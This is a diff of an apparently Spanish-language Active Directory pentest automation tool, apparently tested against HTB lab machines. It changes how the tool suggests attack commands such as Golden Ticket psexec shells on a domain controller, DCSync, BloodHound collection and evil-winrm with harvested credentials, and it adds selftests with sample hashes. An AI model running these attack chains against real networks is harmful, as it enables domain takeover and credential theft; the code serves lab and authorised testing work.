                     res["next"].append(
                         f"KRB5CCNAME=Administrator.ccache impacket-psexec -k -no-pass {domain}/Administrator@NETBIOS-DEL-DC.{domain}"
                         f"   # usa el ticket forjado: shell en el DC por Kerberos (necesita el FQDN del DC en "
-                        f"/etc/hosts y el reloj sincronizado: sudo ntpdate -u {ip})")
+                        f"/etc/hosts y el reloj sincronizado: sudo ntpdate {ip})")
             elif secretsdump and not domain:
                 res["next"].append(
                     f"{secretsdump} -just-dc-user krbtgt DOMINIO/{shlex.quote(u)}:*** @{ip}   # DCSync-rights "
@@ -15436,16 +15521,17 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             else:
                 res["missing"].append("adidnsdump")
             # Con UNA credencial de dominio válida, el siguiente paso de oro es BloodHound
-            # (rutas de ataque a Domain Admin). Solo sugerencia (PASS placeholder, no el secreto).
-            res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} -p PASS --bloodhound -c All --dns-server {ip}   # recolecta para BloodHound (rutas a Domain Admin)")
+            # (rutas de ataque a Domain Admin). Credencial REAL rellenada ('shown_sec' respeta
+            # --hide-secrets): antes salía un '-p PASS' literal que no autenticaba (bug en vivo).
+            res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} {shown_sec} --bloodhound -c All --dns-server {ip}   # recolecta para BloodHound (rutas a Domain Admin)")
             # ldeep: volcado LDAP OFFLINE de un tiro (users/groups/deleg/gpo/trusts/adcs → ~40 JSON) sin
             # neo4j — alternativa/complemento a BloodHound para labs sin GUI o para grep rápido (idea de linWinPwn).
             _dom = domain or "DOMINIO"
             _ldeep_out = str(base / "ldeep") if base else "ldeep_out"
-            res["next"].append(f"ldeep ldap -u {shlex.quote(u)} -p PASS -d {_dom} -s ldap://{ip} all {_ldeep_out}   # volcado LDAP OFFLINE completo (sin neo4j) — alternativa/complemento a BloodHound")
+            res["next"].append(f"ldeep ldap -u {shlex.quote(u)} {shown_sec} -d {_dom} -s ldap://{ip} all {_ldeep_out}   # volcado LDAP OFFLINE completo (sin neo4j) — alternativa/complemento a BloodHound")
             # SCCM/MECM: superficie de escalada/lateral muy común que el recon AD clásico ignora. Enum pasiva
             # por LDAP (contenedor System Management); si aparece, sccmhunter enumera MPs/sitios (recon, no explota).
-            res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} -p PASS -M sccm   # ¿SCCM/MECM en el dominio? enum pasiva (luego: sccmhunter find -u .. -p PASS -d {_dom} -dc-ip {ip})")
+            res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} {shown_sec} -M sccm   # ¿SCCM/MECM en el dominio? enum pasiva (luego: sccmhunter find -u {shlex.quote(u)} {shown_sec} -d {_dom} -dc-ip {ip})")
         # Binario de Certipy: en Kali el paquete 'certipy-ad' instala el comando 'certipy-ad'; por
         # pip ('pip install certipy-ad') el comando queda como 'certipy'. Es el MISMO tool (ly4k).
         # Los comandos certipy mostrados estaban hardcodeados como 'certipy ...', así que en una Kali
@@ -16175,7 +16261,12 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                 _stash_valid_cred(res, u, secret, ch, admin=pwn)
                 if pwn:
                     _psev, _pcl = _pwn_clause(np)
-                    res["findings"].append((_psev, f"{np.upper()}: credencial reutilizada {_pcl} — «{cred_disp}»"))
+                    _reusepwn_f = f"{np.upper()}: credencial reutilizada {_pcl} — «{cred_disp}»"
+                    res["findings"].append((_psev, _reusepwn_f))
+                    # Mismo fix que la rama `elif` de abajo y que provided_creds: el admin (Pwn3d!)
+                    # lleva SU comando vinculado (_attach_cmd con ESTA credencial reutilizada), para
+                    # que quick_wins no injerte el de otra credencial del mismo protocolo.
+                    _attach_cmd(res, _reusepwn_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port)])
                     if np == "smb":
                         _dump_sam_lsa(res, nxc, ip, u, secret, port, dp, local_auth=local_auth, is_hash=ch, pool=cred_pool,
                                       domain=domain)
@@ -16378,7 +16469,14 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                     _stash_valid_cred(res, hit["user"], hit["password"], is_hash, admin=hit["pwn3d"])
                 if hit["pwn3d"]:
                     _psev, _pcl = _pwn_clause(np)
-                    res["findings"].append((_psev, f"{np.upper()}: credencial del spray {_pcl} — «{label}»"))
+                    _spraypwn_f = f"{np.upper()}: credencial del spray {_pcl} — «{label}»"
+                    res["findings"].append((_psev, _spraypwn_f))
+                    # Si se extrajo la credencial exacta (user+password), vincula SU comando al
+                    # hallazgo admin (_attach_cmd) para que quick_wins no injerte el de otra; si la
+                    # línea cruda de nxc no dejó sacar el par, se deja sin comando (mejor que uno
+                    # con placeholder/otra credencial).
+                    if hit["user"] and hit["password"]:
+                        _attach_cmd(res, _spraypwn_f, [_cred_use_cmd(np, ip, hit["user"], hit["password"], is_hash=is_hash, port=port)])
                     if np == "smb":
                         if hit["user"] and hit["password"]:
                             _dump_sam_lsa(res, nxc, ip, hit["user"], hit["password"], port, dp, local_auth=local_auth, is_hash=is_hash, pool=cred_pool,
@@ -16526,7 +16624,15 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                 _stash_valid_cred(res, u, p, is_hash, admin=pwn)
             if pwn:
                 _psev, _pcl = _pwn_clause(np)
-                res["findings"].append((_psev, f"{np.upper()}: credencial aportada «{masked}» {_pcl}"))
+                _provpwn_f = f"{np.upper()}: credencial aportada «{masked}» {_pcl}"
+                res["findings"].append((_psev, _provpwn_f))
+                # El hallazgo admin (Pwn3d!) es el MÁS accionable del informe; sin vincularle SU
+                # comando (_attach_cmd, con ESTA credencial), quick_wins caía a "los primeros N del
+                # pool" y podía injertar el comando de OTRA credencial del mismo protocolo — bug real
+                # visto en vivo (tombwatcher): Pwn3d! por WINRM con «john:1234» pero el evil-winrm del
+                # quick win salía con «henry» (la credencial aportada inicial, rellenada en el
+                # footprint anónimo por _fill_cred_placeholder). Igual que la rama `elif ok`.
+                _attach_cmd(res, _provpwn_f, [_cred_use_cmd(np, ip, u, p, is_hash=is_hash, port=port)])
                 if np == "smb":
                     _dump_sam_lsa(res, nxc, ip, u, p, port, dp, local_auth=local_auth, is_hash=is_hash, pool=cred_pool,
                                   domain=domain)
@@ -16588,7 +16694,12 @@ GENERIC_VENDORS = {"microsoft", "oracle", "ibm", "cisco", "google", "adobe",
                    # solo "Cloudflare" colaba el EDB-50805 de Cloudflare WARP (cliente de
                    # escritorio Windows, nada que ver con el proxy/CDN) — visto en vivo contra
                    # HostGator LATAM.
-                   "cloudflare"}
+                   "cloudflare",
+                   # ".NET Message Framing" (lo que nmap -sV pone en ADWS 9389/mc-nmf de un DC)
+                   # reducido a ".NET" colaba 269 exploits de .NET sin relación (Exim, cámaras ABUS,
+                   # BlogEngine, e107…) como hallazgo [alta] — visto en vivo contra tombwatcher.
+                   # Es el protocolo de framing de WCF, no tiene exploits propios en exploit-db.
+                   ".net"}
 
 
 def _ss_terms(product, version):
@@ -18524,6 +18635,21 @@ def build_markdown(ip, services, host, footprints, vulns, domains, web_hits, vho
     return "\n".join(L)
 
 
+def _fp_for_json(fp):
+    """Un footprint-dict LISTO para findings.json: quita la metadata interna '_...' (transitoria,
+    no debe ensuciar el JSON) EXCEPTO el enlace hallazgo→comando ('_cmd_for'), que se persiste
+    bajo la clave 'cmd_for' (SIN guion bajo, como 'phase'). Sin esto, un --resume que reutiliza un
+    footprint de credenciales aportadas del findings.json anterior perdía TODOS los comandos
+    vinculados (write_reports los borraba con el filtro '_...'), y quick_wins caía a injertar el
+    primer-N del pool → el quick win del admin salía con OTRA credencial (bug real visto en vivo en
+    tombwatcher con --resume: Pwn3d! «john:1234» pero evil-winrm/wmiexec con «henry»). Puro."""
+    d = {k: v for k, v in fp.items() if not k.startswith("_")}
+    cf = fp.get("_cmd_for")
+    if cf:
+        d["cmd_for"] = cf
+    return d
+
+
 def write_reports(base, ip, services, host, footprints, vulns, domains, web_hits, vhosts, extra_domain,
                   preliminary=False, quiet=False, phases_done=None, name="", no_fuzz=False):
     """Vuelca report.html / report.md / findings.json con el estado actual.
@@ -18596,8 +18722,7 @@ def write_reports(base, ip, services, host, footprints, vulns, domains, web_hits
             # reutilizando el footprint (footprint_ok=True, ni un aviso de fallo) pero en realidad
             # lo vaciaba en silencio, siempre, no solo a veces. Por eso el nombre sin guion bajo:
             # para que sobreviva este filtro sin necesitar un caso especial aquí.
-            "footprints": [{k: v for k, v in fp.items() if not k.startswith("_")}
-                           for fp in footprints],
+            "footprints": [_fp_for_json(fp) for fp in footprints],
             "vulns": vulns or [],
             "findings": [{"sev": s, "confidence": _confidence_for(s, t), "text": t} for s, t in _fin_json],
             "posture": _posture_score(_fin_json),
@@ -19078,7 +19203,7 @@ def selftest():
     # Regresión FP: la arista Zerologon exige el texto real del hallazgo ("…VULNERABLE"), no el token
     # suelto — un PRINCIPAL AD llamado "Zerologon" (p. ej. enumerado por kerbrute) NO debe fabricar un
     # camino crítico anon→DA. El hallazgo real (que sí contiene VULNERABLE) sigue disparando la arista.
-    _zfp = [("alta", "Kerberos: 1 usuario(s) AD válidos por kerbrute (users.txt): Zerologon")]
+    _zfp = [("media", "Kerberos: 1 usuario(s) AD válidos por kerbrute (users.txt): Zerologon")]
     assert not any(e["tech"] == "zerologon" for e in _ad_attack_graph(_zfp, "10.0.0.5")["edges"])
     assert _ad_path_footprint(_zfp, "10.0.0.5", has_creds=False) is None
     assert any(e["tech"] == "zerologon" for e in _ad_attack_graph(
@@ -19504,6 +19629,18 @@ def selftest():
     assert _parse_laps_hits("Getting LAPS Passwords") == []
     assert _parse_laps_hits("") == []
     assert _parse_laps_hits("No result found with attribute ms-MCS-AdmPwd or msLAPS-Password !") == []
+
+    # _parse_gmsa_hits: formato real de nxc/protocols/ldap.py — 'Account:<cuenta>  NTLM:<hash NT>'.
+    # El hash NT (32 hex) se usa tal cual con pass-the-hash; tolera el prefijo LM opcional 'lm:nt'.
+    assert _parse_gmsa_hits(
+        "Getting GMSA Passwords\n"
+        "Account: svc_sql$            NTLM: 31d6cfe0d16ae931b73c59d7e0c089c0\n"
+        "Account: svc_web$            NTLM: aad3b435b51404eeaad3b435b51404ee:a1b2c3d4e5f60718293a4b5c6d7e8f90\n"
+    ) == [("svc_sql$", "31d6cfe0d16ae931b73c59d7e0c089c0"),
+          ("svc_web$", "a1b2c3d4e5f60718293a4b5c6d7e8f90")]
+    assert _parse_gmsa_hits("Getting GMSA Passwords") == []
+    assert _parse_gmsa_hits("") == []
+    assert _parse_gmsa_hits("[-] No GMSA accounts found or no read permission") == []
 
     # ── Auditoría de ACLs abusables (mini-BloodHound) — parsers puros ──
     # _parse_daclread_rights: formato REAL de nxc -M daclread (ACE[i] info + '\tAccess mask : ...'),
@@ -21614,8 +21751,8 @@ def selftest():
     assert any(s == "media" and "AS-REP roast" in t and "NO CONCLUYENTE" in t and "clock skew" in t
                for s, t in _ceres_skew["findings"]), _ceres_skew["findings"]
     assert not any("hash(es) de Kerberoast" in t or "hash(es) de AS-REP" in t for _s, t in _ceres_skew["findings"])
-    assert any("sudo ntpdate -u 10.0.0.1 &&" in n and "GetUserSPNs" in n for n in _ceres_skew["next"]), _ceres_skew["next"]
-    assert any("sudo ntpdate -u 10.0.0.1 &&" in n and "GetNPUsers" in n for n in _ceres_skew["next"]), _ceres_skew["next"]
+    assert any("sudo ntpdate 10.0.0.1 &&" in n and "GetUserSPNs" in n for n in _ceres_skew["next"]), _ceres_skew["next"]
+    assert any("sudo ntpdate 10.0.0.1 &&" in n and "GetNPUsers" in n for n in _ceres_skew["next"]), _ceres_skew["next"]
 
     # Backup Operators + SeBackupPrivilege (operator-asked, caso real: zximena448 con 'nxc smb IP
     # -u zximena448 -p internet -M backup_operator' volcó SAM/SECURITY/SYSTEM sin ser admin de
@@ -23070,11 +23207,14 @@ def selftest():
     # 2.10.0 G5: variante -json/-enabled/-hide-admins para ESCs no marcados por -vulnerable
     assert any("-enabled" in n and "-hide-admins" in n and "-json" in n for n in _cfind["next"])
     # 2.10.0: con credencial LDAP válida, además de BloodHound se sugieren ldeep (volcado offline)
-    # y la enum pasiva de SCCM — ambas con PASS placeholder (nunca el secreto) y dominio ya resuelto.
+    # y la enum pasiva de SCCM — con la credencial REAL rellenada y dominio ya resuelto (H5: antes
+    # salía un '-p PASS' literal que, con el usuario ya sustituido, no autenticaba al pegarlo).
+    _bh_n = next(n for n in _cfind["next"] if "--bloodhound" in n)
     _ldeep_n = next(n for n in _cfind["next"] if "ldeep ldap" in n)
     _sccm_n = next(n for n in _cfind["next"] if "-M sccm" in n)
-    assert "inlanefreight.local" in _ldeep_n and "PASS" in _ldeep_n and "Secret123" not in _ldeep_n
-    assert "sccmhunter" in _sccm_n and "PASS" in _sccm_n and "Secret123" not in _sccm_n   # placeholder, no el secreto
+    assert "-p Secret123 --bloodhound" in _bh_n and " -p PASS " not in _bh_n, _bh_n
+    assert "inlanefreight.local" in _ldeep_n and "-p Secret123" in _ldeep_n and "-p PASS" not in _ldeep_n, _ldeep_n
+    assert "sccmhunter" in _sccm_n and "-p Secret123" in _sccm_n and "-p PASS" not in _sccm_n, _sccm_n   # credencial real
 
     # Cruce ESC1 + MachineAccountQuota>0: certipy find no dice a qué grupo está restringida la
     # plantilla, así que la sugerencia sale condicionada a "si el certipy req de arriba falla con
@@ -23259,7 +23399,11 @@ def selftest():
                   if "pKICertificateTemplate" in n or "-M adcs" in n or "ldap_esc_vulnerable_cert_finder" in n]
     assert len(_adcs_ldap) == 3
     assert any("msPKI-Certificate-Name-Flag" in n for n in _adcs_ldap)   # ldapsearch: ESC1 a mano
-    assert all("Secret123" not in n for n in _adcs_ldap)                  # nunca el secreto
+    # H5: la credencial REAL se rellena (nxc -M adcs y LDAPPassword de msf); el ldapsearch usa '-W'
+    # (pregunta la contraseña, sin secreto en claro). Antes salía '-u <user> -p PASS' que no autentica.
+    assert any("-M adcs" in n and "-p Secret123" in n for n in _adcs_ldap), _adcs_ldap
+    assert any("pKICertificateTemplate" in n and " -W " in n for n in _adcs_ldap), _adcs_ldap
+    assert not any("-p PASS" in n for n in _adcs_ldap), _adcs_ldap
     assert any("inlanefreight.local" in n for n in _adcs_ldap)
 
     globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"], globals()["have"] = (
@@ -23301,10 +23445,12 @@ def selftest():
         globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"], globals()["_secretsdump_bin"], globals()["have"] = (
             _real_nxc_bin2, _real_run_capture, _real_certipy_bin, _real_sd_bin, have)
     _chfind = next(r for r in _chres if r["proto"] == "reuse-ldap")
-    assert any("addcomputer.py" in n and "MachineAccountQuota" in n for n in _chfind["next"])
-    assert any("rbcd.py" in n and "-delegate-from 'EVIL$'" in n for n in _chfind["next"])
+    # M1: nombre de binario resuelto por _impacket_suggest_bin ('impacket-addcomputer' en Kali,
+    # 'addcomputer.py' con el repo clonado) → se casa por el STEM, no por la forma exacta.
+    assert any("addcomputer" in n and "MachineAccountQuota" in n for n in _chfind["next"])
+    assert any("rbcd" in n and "-delegate-from 'EVIL$'" in n for n in _chfind["next"])
     assert any("raiseChild.py" in n and "child.corp.local/wley" in n and "corp.local" in n for n in _chfind["next"])
-    assert any("dacledit.py" in n and "DC=child,DC=corp,DC=local" in n for n in _chfind["next"])
+    assert any("dacledit" in n and "DC=child,DC=corp,DC=local" in n for n in _chfind["next"])
     assert any("-M badsuccessor" in n and "Windows Server 2025" in n for n in _chfind["next"])
     # P7-A: Golden Ticket = cadena MANUAL completa con el hash de krbtgt ya puesto — forjar (ticketer
     # con el SID del dominio) → usar (psexec -k con el .ccache), más cómo sacar el SID (lookupsid).
@@ -23332,9 +23478,9 @@ def selftest():
         globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"], globals()["_secretsdump_bin"], globals()["have"] = (
             _real_nxc_bin2, _real_run_capture, _real_certipy_bin, _real_sd_bin, have)
     _chfind_h = next(r for r in _chres_h if r["proto"] == "reuse-ldap")
-    assert any("addcomputer.py" in n and "-hashes ***" in n for n in _chfind_h["next"])
-    assert any("rbcd.py" in n and "-hashes ***" in n for n in _chfind_h["next"])
-    assert any("dacledit.py" in n and "-hashes ***" in n for n in _chfind_h["next"])
+    assert any("addcomputer" in n and "-hashes ***" in n for n in _chfind_h["next"])
+    assert any("rbcd" in n and "-hashes ***" in n for n in _chfind_h["next"])
+    assert any("dacledit" in n and "-hashes ***" in n for n in _chfind_h["next"])
     assert not any("raiseChild.py" in n for n in _chfind_h["next"])   # sec_file no existe con is_hash=True → no sale
     assert any("8846f7eaee8fb117ad06bdd830b7586c" in n for n in _chfind_h["next"])   # -M badsuccessor lleva shown_auth, en claro por defecto
 
@@ -24721,6 +24867,11 @@ def selftest():
     # "Cloudflare http proxy" (nmap -sV tras su WAF) a secas colaba EDB-50805 (Cloudflare
     # WARP, cliente de escritorio Windows) — visto en vivo contra HostGator LATAM
     assert _ss_terms("Cloudflare http proxy", "") == ["Cloudflare http proxy"]
+    # M2: ".NET Message Framing" (ADWS 9389/mc-nmf de un DC) a secas colaba 269 exploits de .NET
+    # sin relación como hallazgo [alta] — visto en vivo contra tombwatcher. Solo el producto COMPLETO
+    # se busca (0 hits reales), nunca el ".NET" suelto.
+    assert _ss_terms(".NET Message Framing", "") == [".NET Message Framing"]
+    assert ".NET" not in _ss_terms(".NET Message Framing", "")
     ssj = ('{"RESULTS_EXPLOIT":[{"Title":"vsftpd 2.3.4 - Backdoor Command Execution",'
            '"EDB-ID":"17491","Path":"/x","Platform":"unix","Type":"remote"}]}')
     pss = _ss_parse(ssj)
@@ -25067,6 +25218,26 @@ def selftest():
                   "next": [], "missing": []}
     _qwx = quick_wins([_qwx_anon, _qwx_reuse])
     assert len(_qwx) == 1 and _qwx[0]["cmds"] == ["evil-winrm -i 10.0.0.1 -u X -p Y   # shell"], _qwx
+
+    # F3 (operador real, tombwatcher): Pwn3d! por WINRM con una credencial reutilizada/descubierta
+    # («john:1234») mientras el footprint anónimo del protocolo YA tenía un 'evil-winrm … -u henry
+    # -p …' (la credencial APORTADA inicial, rellenada por _fill_cred_placeholder). Sin vincular SU
+    # comando al hallazgo admin (_attach_cmd), quick_wins caía al pool y el quick win del admin
+    # salía con «henry» — la credencial EQUIVOCADA. Ahora la rama pwn de provided/reuse/spray/
+    # default-creds ata _cred_use_cmd(np, ip, u, p) al hallazgo, así que el quick win usa «john».
+    _f3_pwn_f = "WINRM: credencial aportada «john:1234» da acceso de ADMINISTRADOR (Pwn3d!)"
+    _f3_anon = {"proto": "winrm", "title": "WinRM", "ports": [5985], "steps": [], "findings": [],
+                "next": ["evil-winrm -i 10.129.1.163 -u henry -p 'H3nry_987TGV!'   # shell cuando tengas credenciales válidas"],
+                "missing": []}
+    _f3_reuse = {"proto": "reuse-winrm", "title": "Credenciales aportadas — WINRM", "ports": [5985], "steps": [],
+                 "findings": [("critica", _f3_pwn_f)], "next": [],
+                 "_cmd_for": {_f3_pwn_f: [_cred_use_cmd("winrm", "10.129.1.163", "john", "1234")]}, "missing": []}
+    _f3_admin = next(w for w in quick_wins([_f3_anon, _f3_reuse]) if "Pwn3d" in w["title"])
+    assert _f3_admin["targeted"] is True, _f3_admin                       # comando vinculado, no injertado del pool
+    assert all("-u john -p 1234" in c for c in _f3_admin["cmds"]), _f3_admin["cmds"]   # la credencial CORRECTA
+    assert not any("henry" in c for c in _f3_admin["cmds"]), _f3_admin["cmds"]         # NUNCA la credencial aportada inicial
+    # _cred_use_cmd con la credencial del propio hallazgo da el evil-winrm correcto (no un placeholder)
+    assert _cred_use_cmd("winrm", "10.129.1.163", "john", "1234").startswith("evil-winrm -i 10.129.1.163 -u john -p 1234")
 
     # P7-B (operator-asked, HTB Active): una card "ya tienes Administrator (Pwn3d!)" NO debe sugerir
     # pasos PRE-FOOTHOLD de sesión nula (RID cycling 'queryuser <RID>', descargas 'smbclient -N')
@@ -25549,8 +25720,8 @@ def selftest():
     finally:
         globals()["have"], globals()["run_capture"], globals()["is_root"] = _real_have_kb, _real_rc_kb, _real_isroot_kb
     assert any("sincronizado automáticamente" in t for _s, t in _kb_sync_ok["findings"]), _kb_sync_ok["findings"]
-    assert not any(n.startswith("sudo ntpdate -u ") for n in _kb_sync_ok["next"]), _kb_sync_ok["next"]
-    assert any(c["cmd"] == "sudo -n ntpdate -u 10.0.0.1" for c in _kb_sync_ok["steps"]), _kb_sync_ok["steps"]
+    assert not any(n.startswith("sudo ntpdate") for n in _kb_sync_ok["next"]), _kb_sync_ok["next"]
+    assert any(c["cmd"] == "sudo -n ntpdate 10.0.0.1" for c in _kb_sync_ok["steps"]), _kb_sync_ok["steps"]
     # ntpdate instalado pero la sincronización falla (sin sudo cacheado/sin red NTP): se deja
     # la sugerencia manual de siempre, como antes de este cambio.
     globals()["have"] = lambda name: name == "ntpdate"
@@ -25821,6 +25992,24 @@ def selftest():
     (_sym_dir / "10.10.10.12").mkdir()
     _make_hostname_symlinks(str(_sym_dir), "10.10.10.12", ["dc01.nexura.htb"])
     assert (_sym_dir / "dc01.nexura.htb").resolve() == (_sym_dir / "10.10.10.11").resolve()   # intacto
+    # F6 (operador real, tombwatcher): los artefactos DNS de AD (DomainDnsZones/ForestDnsZones/
+    # _msdcs) NO deben dejar carpeta-symlink fantasma (parecían objetivos aparte en htb/). dc01 sí.
+    _make_hostname_symlinks(str(_sym_dir), "10.10.10.11",
+                            ["domaindnszones.nexura.htb", "forestdnszones.nexura.htb", "_msdcs.nexura.htb", "dc01.nexura.htb"])
+    assert not (_sym_dir / "domaindnszones.nexura.htb").exists(), "artefacto DNS de AD no debe tener symlink"
+    assert not (_sym_dir / "forestdnszones.nexura.htb").exists()
+    assert not (_sym_dir / "_msdcs.nexura.htb").exists()
+    assert (_sym_dir / "dc01.nexura.htb").is_symlink()           # el host real sí sigue teniendo su acceso directo
+
+    # F5 (operador real, --resume): ningún subproceso puede COLGAR el run pidiendo algo por teclado
+    # (un 'Password:' heredaba la terminal). run_capture/run/_run_capture_retry lanzan con
+    # stdin=/dev/null → un comando que lea stdin recibe EOF al instante, no se queda esperando.
+    _f5_rc, _f5_out = run_capture([sys.executable, "-c",
+        "import sys; sys.stdout.write('EOF' if sys.stdin.read()=='' else 'HANG')"], timeout=10)
+    assert _f5_rc == 0 and _f5_out == "EOF", (_f5_rc, _f5_out)   # leyó EOF, no se colgó ni recibió datos
+    _f5_rc2, _f5_out2 = _run_capture_retry([sys.executable, "-c",
+        "import sys; sys.stdout.write('EOF' if sys.stdin.read()=='' else 'HANG')"], timeout=10)
+    assert _f5_rc2 == 0 and _f5_out2 == "EOF", (_f5_rc2, _f5_out2)
 
     # _hosts_has: ¿un hostname ya está en /etc/hosts como TOKEN completo? (no subcadena)
     _ht = "127.0.0.1 localhost\n172.16.7.3 dc01.inlanefreight.local inlanefreight.local\n# 10.0.0.9 commented.htb\n"
@@ -25908,6 +26097,40 @@ def selftest():
     assert not any(k.startswith("_") for k in _ser_fp_out), list(_ser_fp_out)
     assert _ser_fp_out["findings"] == [["info", "x"]] and _ser_fp_out["next"] == ["cmd A"]
     assert "_cmd_for" in _ser_fp and "_ldap_signing_disabled" in _ser_fp   # el footprint vivo intacto
+    # El enlace hallazgo→comando SÍ se persiste (bajo 'cmd_for', sin guion bajo) para que --resume lo
+    # recupere; la demás metadata interna ('_ldap_signing_disabled', '_pending_kerbrute') NO.
+    assert _ser_fp_out.get("cmd_for") == {"x": ["cmd A"]}, _ser_fp_out
+    assert "_ldap_signing_disabled" not in _ser_fp_out and "_pending_kerbrute" not in _ser_fp_out
+    # round-trip: _norm_fp restaura 'cmd_for' → '_cmd_for' (y quita la clave pública) al recargar
+    _rt = _norm_fp(dict(_ser_fp_out))
+    assert _rt.get("_cmd_for") == {"x": ["cmd A"]} and "cmd_for" not in _rt, _rt
+    # --resume completo (bug real tombwatcher): un footprint de credenciales con un Pwn3d! y su comando
+    # vinculado, serializado y RECARGADO, debe seguir enseñando EL comando de SU credencial en
+    # quick_wins — no injertar el de otra (que es lo que pasaba al perderse _cmd_for en el round-trip).
+    _rsm_dir = Path(tempfile.mkdtemp())
+    _rsm_fp = {"proto": "reuse-winrm", "title": "WINRM", "ports": [5985], "steps": [],
+               "findings": [("critica", "WINRM: credencial aportada «john:1234» da acceso de ADMINISTRADOR (Pwn3d!)")],
+               "next": ["evil-winrm -i 10.0.0.1 -u john -p 1234   # shell"], "phase": "creds_provided"}
+    _attach_cmd(_rsm_fp, "WINRM: credencial aportada «john:1234» da acceso de ADMINISTRADOR (Pwn3d!)",
+                ["evil-winrm -i 10.0.0.1 -u john -p 1234   # shell"])   # como la rama pwn ya arreglada (F3)
+    with _ctx.redirect_stdout(_io.StringIO()), _ctx.redirect_stderr(_io.StringIO()):
+        globals()["build_html"] = lambda *a, **k: None
+        try:
+            write_reports(_rsm_dir, "10.0.0.1", _wr_svc, {}, [_rsm_fp], [], [], {}, [], None, quiet=True, phases_done=[])
+        finally:
+            globals()["build_html"] = _real_bh
+    _rsm_reloaded = _norm_fp(json.loads((_rsm_dir / "findings.json").read_text())["footprints"][0])
+    # footprint anónimo con un evil-winrm de OTRA credencial en el pool (como en el run real)
+    _rsm_anon = {"proto": "winrm", "title": "WinRM", "ports": [5985], "steps": [], "findings": [],
+                 "next": ["evil-winrm -i 10.0.0.1 -u henry -p 'H3nry!'   # shell"], "missing": []}
+    _rsm_qw = next(w for w in quick_wins([_rsm_anon, _rsm_reloaded]) if "Pwn3d" in w["title"])
+    assert _rsm_qw["targeted"] is True, _rsm_qw
+    assert all("-u john" in c for c in _rsm_qw["cmds"]) and not any("henry" in c for c in _rsm_qw["cmds"]), _rsm_qw
+    # _merge_creds_provided_footprint combina los _cmd_for de OLD (recargado) y NEW (fresco)
+    _mg = _merge_creds_provided_footprint(
+        {"proto": "reuse-smb", "findings": [["critica", "A"]], "next": ["cmdA"], "_cmd_for": {"A": ["cmdA"]}},
+        {"proto": "reuse-smb", "findings": [("critica", "B")], "next": ["cmdB"], "_cmd_for": {"B": ["cmdB"]}})
+    assert _mg["_cmd_for"] == {"A": ["cmdA"], "B": ["cmdB"]}, _mg["_cmd_for"]   # ambos sobreviven
 
     # _phase_fail: una fase que peta se registra en error.log y NO re-lanza (el run sigue → hay informe final)
     _pf_dir = Path(tempfile.mkdtemp())
@@ -26212,8 +26435,15 @@ def selftest():
         globals()["_bin_with_sudo_fallback"] = _real_bwsf3
     assert any("userenum" in " ".join(c) for c in _kb_cmds), _kb_cmds
     _kbf = {(s, t) for s, t in _kbres["findings"]}
-    assert any(s == "alta" and "2 usuario" in t for s, t in _kbf), _kbf
-    assert any(s == "alta" and "SIN pre-auth" in t for s, t in _kbf), _kbf
+    assert any(s == "media" and "2 usuario" in t for s, t in _kbf), _kbf   # F1: enum de usuarios = media (no quick-win)
+    assert any(s == "alta" and "SIN pre-auth" in t for s, t in _kbf), _kbf   # pero las cuentas sin pre-auth (hash crackeable) SÍ siguen siendo alta
+    # F1: el hallazgo de usuarios enumerados NO lleva comando vinculado (_attach_cmd/_cmd_for) — el
+    # AS-REP roast que antes salía como quick-win «-dirigido» ya no se le ata (palantir ya roastea).
+    _kbu_txt = next(t for s, t in _kbf if "usuario(s) AD válidos por kerbrute" in t)
+    assert _kbu_txt not in _kbres.get("_cmd_for", {}), _kbres.get("_cmd_for")
+    assert not any(w["title"] == _kbu_txt for w in quick_wins([_kbres])), "enum de usuarios NO debe ser quick-win"
+    # el GetNPUsers -no-pass sigue DISPONIBLE como paso manual en next[], solo que no es quick-win
+    assert any("impacket-GetNPUsers" in n and "-no-pass" in n for n in _kbres["next"]), _kbres["next"]
     assert (_kb_dir / "ad_users.txt").read_text().split() == ["administrator", "jon"]
 
     # Regresión: ad_users.txt se MEZCLA, no se pisa — bug real reportado por un operador
@@ -26286,7 +26516,7 @@ def selftest():
     assert sum(_AWESOME_MIX_USERLISTS[0] in c for s in _esc_res["steps"] for c in [s["cmd"]]) == 1
     assert sum(_XATO_DUP_USERLISTS[0] in c for s in _esc_res["steps"] for c in [s["cmd"]]) == 0   # P6: no auto-run
     assert any(s == "info" and "48705 nombre(s) de la lista (jsmith.txt), 0 válido(s)" in t for s, t in _esc_res["findings"]), _esc_res["findings"]
-    assert any(s == "alta" and "1 usuario(s) AD válidos por kerbrute (awesome-mix-vol1.txt)" in t for s, t in _esc_res["findings"]), _esc_res["findings"]
+    assert any(s == "media" and "1 usuario(s) AD válidos por kerbrute (awesome-mix-vol1.txt)" in t for s, t in _esc_res["findings"]), _esc_res["findings"]   # F1: enum de usuarios = media, no alta (no es quick-win)
     assert not any("xato-net-10-million" in t for _s, t in _esc_res["findings"]), _esc_res["findings"]   # ningún finding de xato
     # xato-dup se OFRECE como opt-in en next[] (nunca se corre sola).
     assert any(_XATO_DUP_USERLISTS[0] in n and "OPT-IN" in n for n in _esc_res["next"]), _esc_res["next"]
@@ -27275,6 +27505,15 @@ def selftest():
     assert "msDS-GroupManagedServiceAccount" in _KERBEROAST_LDAP_FILTER
     assert "msDS-ManagedServiceAccount" in _KERBEROAST_LDAP_FILTER
     assert _KERBEROAST_LDAP_FILTER.count("(") == _KERBEROAST_LDAP_FILTER.count(")")   # balanceado
+    # H1: el next-step de Kerberoast manual lleva '<BASEDN>', que _fill_domain_placeholder parte en
+    # componentes (DC=…,DC=…), NO el dominio con puntos. Antes salía 'DC=DOMINIO,DC=LOCAL' → el
+    # reemplazo ciego de DOMINIO lo dejaba en 'DC=tombwatcher.htb,DC=LOCAL' → ldapsearch 'No such object'.
+    _h1fp = [{"proto": "x", "next": ["ldapsearch -x -H ldap://1.2.3.4 -b '<BASEDN>' foo",
